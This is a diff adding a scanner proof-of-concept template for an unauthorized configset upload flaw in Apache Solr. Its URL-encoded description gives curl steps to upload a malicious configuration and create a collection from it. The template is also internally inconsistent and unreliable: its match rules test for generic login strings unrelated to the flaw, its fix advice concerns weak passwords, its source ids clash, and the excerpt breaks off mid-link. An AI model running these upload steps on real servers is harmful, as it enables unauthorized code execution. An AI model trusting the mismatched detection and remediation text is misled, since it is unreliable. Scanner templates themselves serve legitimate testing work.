@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-20141'
+Name: 'Apache Solr未授权上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/cluster/configs?omitHeader=true'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr未授权上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E需要solr以cloud模式启动，特征是：%3Cbr%3E
+  %3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690903196.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E会有一个cloud的功能 。%3C/p%3E
+  %3Cp%3E编译一个恶意配置：%3C/p%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690557004.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E在对应目录下依次执行以下shell命令。%3C/p%3E
+  %3Cp%3E/solr-7.7.0/server/solr/configsets/sample_techproducts_configs/conf%3C/p%3E
+  %3Cp%3Ezip -r - * > mytest.zip%3C/p%3E
+  %3Cp%3Ecurl -X POST --header "Content-Type:application/octet-stream" --data-binary @mytest.zip "http://127.0.0.1:8983/solr/admin/configs?action=UPLOAD&name=mytest" #注册一个配置文件集合为mytest%3C/p%3E
+  %3Cp%3Ecurl "http://127.0.0.1:8983/api/cluster/configs?omitHeader=true" #查询配置文件集合是否上传成功%3C/p%3E
+  %3Cp%3Ecurl "http://127.0.0.1:8983/solr/admin/configs?action=CREATE&name=mytest2&baseConfigSet=mytest&configSetProp.immutable=false&wt=xml&omitHeader=true"%3C/p%3E
+  %3Cp%3Ecurl "http://127.0.0.1:8983/solr/admin/collections?action=CREATE&name=mytest&numShards=1&replicationFactor=1&wt=xml&collection.configName=mytest2" #使用之前上传的配置文件集合为mytest%3C/p%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-64691）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164691
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690903196.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690557004.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690399479.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr未授权上传漏洞
+    Description: |
+      【语料描述】Apache Solr未授权上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E需要solr以cloud模式启动，特征是：%3Cbr%3E
+      %3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690903196.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E会有一个cloud的功能 。%3C/p%3E
+      %3Cp%3E编译一个恶意配置：%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270690557004.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E在对应目录下依次执行以下shell命令。%3C/p%3E
+      %3Cp%3E/solr-7.7.0/server/solr/configsets/sample_techproducts_configs/conf%3C/p%3E
+      %3Cp%3Ezip -r - * > mytest.zip%3C/p%3E
+      %3Cp%3Ecurl -X POST --header "Content-Type:application/octet-stream" --data-binary @mytest.zip "http://127.0.0.1:8983/solr/admin/configs?action=UPLOAD&name=mytest" #注册一个配置文件集合为mytest%3C/p%3E
+      %3Cp%3Ecurl "http://127.0.0.1:8983/api/cluster/configs?omitHeader=true" #查询配置文件集合是否上传成功%3C/p%3E
+      %3Cp%3Ecurl "http://127.0.0.1:8983/solr/admin/configs?action=CREATE&name=mytest2&baseConfigSet=mytest&configSetProp.immutable=false&wt=xml&omitHeader=true"%3C/p%3E
+      %3Cp%3Ecurl "http://127.0.0.1:8983/solr/admin/collections?action=CREATE&name=mytest&numShards=1&replicationFactor=1&wt=xml&collection.configName=mytest2" #使用之前上传的配置文件集合为mytest%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-64691）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-64691)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-64691). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
